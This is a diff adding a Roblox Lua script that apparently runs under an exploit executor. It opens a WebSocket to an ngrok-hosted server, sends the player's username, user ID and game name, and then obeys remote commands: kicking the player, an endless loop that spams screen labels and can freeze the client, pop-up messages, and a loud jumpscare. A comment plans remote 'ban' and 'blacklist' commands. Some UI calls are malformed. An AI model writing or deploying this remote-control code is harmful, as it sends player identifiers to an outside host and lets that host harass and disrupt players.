@@ -1,0 +1,142 @@
+local WebSocket = WebSocket or syn and syn.websocket or nil
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local MarketplaceService = game:GetService("MarketplaceService")
+
+local LocalPlayer = Players.LocalPlayer
+local Username = LocalPlayer.Name
+local UserId = tostring(LocalPlayer.UserId)
+
+local success, gameInfo = pcall(function()
+	return MarketplaceService:GetProductInfo(game.PlaceId)
+end)
+
+local GameName = success and gameInfo.Name or "Unknown"
+
+
+local ws_url = "wss://shrew-careful-socially.ngrok-free.app"
+local socket = WebSocket.connect(ws_url)
+
+
+
+
+--[[
+added new jump scare command
+
+--coming soon--
+
+new commands on the server side
+blacklist -- kicks you when you try to execute the script
+ban -- just keeps kicking you from the game the server banned you on
+
+
+support for solera
+]]
+
+
+
+local userinfo = string.format(
+	'{ "type": "game", "username": "%s", "userid": "%s", "game": "%s"}',
+	Username,
+	UserId,
+	GameName:gsub('"', "'")
+)
+socket:Send(userinfo)
+
+--kick command
+socket.OnMessage:Connect(function(msg)
+    local list = HttpService:JSONDecode(msg)
+    local command = list.command
+    local message = list.message
+
+    if command == "kick" then
+        if message ~= nil then
+            LocalPlayer:Kick(message)
+            return 1;
+        end
+        LocalPlayer:Kick("You Have Been Kick By NH")  
+    end
+    return 0;
+end)
+--spam command
+socket.OnMessage:Connect(function(msg)
+    local list = HttpService:JSONDecode(msg)
+    local command = list.command
+    local message = list.message
+
+    if command == "spam" then
+        if message ~= nil then
+            while true do
+              local UI = Instance.new("ScreenGui")
+              UI.Parent = LocalPlayer.PlayerGui
+              local frame = Instance.new("TextLabel")
+              frame.Parent = UI
+              frame.Size = UDim2.new(0.18,60.13)
+              frame.Position = UDim2.new(math.random(0,1980),math.random(0,1080))
+              frame.BackgroundColor3 = Color3.fromRGB(98, 18, 105)
+              frame.TextColor3 = Color3.fromRGB(0, 0, 0)
+              frame.Text = message
+            end
+        end
+    local UI = Instance.new("ScreenGui")
+    local frame = Instance.new("TextLabel")
+    frame.Parent = UI
+    frame.Size = UDim2.new(0.18,60.13)
+    frame.Position = UDim2.new(math.random(0,1980),math.random(0,1080))
+    frame.BackgroundColor3 = Color3.fromRGB(98, 18, 105)
+    frame.TextColor3 = Color3.fromRGB(0, 0, 0)
+    frame.Text = " "   
+    end
+end)
+--message command
+socket.OnMessage:Connect(function(msg)
+    local list = HttpService:JSONDecode(msg)
+    local command = list.command
+    local message = list.message
+
+    if command == "message" and message ~= nil then
+        local UI = Instance.new("ScreenGui")
+        UI.Parent = LocalPlayer.PlayerGui
+        local frame = Instance.new("TextLabel")
+        frame.Parent = UI
+        frame.Size = UDim2.new(0.18,60.13)
+        frame.Position = UDim2.new(0.407,0.434)
+        frame.BackgroundColor3 = Color3.fromRGB(98, 18, 105)
+        frame.TextColor3 = Color3.fromRGB(0, 0, 0)
+        frame.Text = message
+
+        wait(5)
+        frame:Destroy()
+    end
+    return    
+end)
+
+--jump scare command
+socket.OnMessage:Connect(function(msg)
+    local list = HttpService:JSONDecode(msg)
+    local command = list.command
+
+    if command == "jumpscare" then
+        local audio = Instance.new("Sound")
+        audio.SoundId = "rbxassetid://18406731725"
+        audio.Volume = 10
+        audio.Parent = LocalPlayer:FindFirstChild("PlayerGui") or LocalPlayer:WaitForChild("PlayerGui")
+
+        local jumpscare = Instance.new("ScreenGui")
+        jumpscare.Name = "JumpscareGUI"
+        jumpscare.ResetOnSpawn = false
+        jumpscare.Parent = LocalPlayer:FindFirstChild("PlayerGui") or LocalPlayer:WaitForChild("PlayerGui")
+
+        local frame = Instance.new("ImageLabel")
+        frame.Parent = jumpscare
+        frame.Size = UDim2.new(1, 0, 1, 0)
+        frame.Position = UDim2.new(0, 0, 0, 0)
+        frame.BackgroundTransparency = 1
+        frame.Image = "rbxassetid://5932165507"
+        frame.ImageTransparency = 0
+
+        audio:Play()
+        wait(5)
+        jumpscare:Destroy()
+    end
+end)
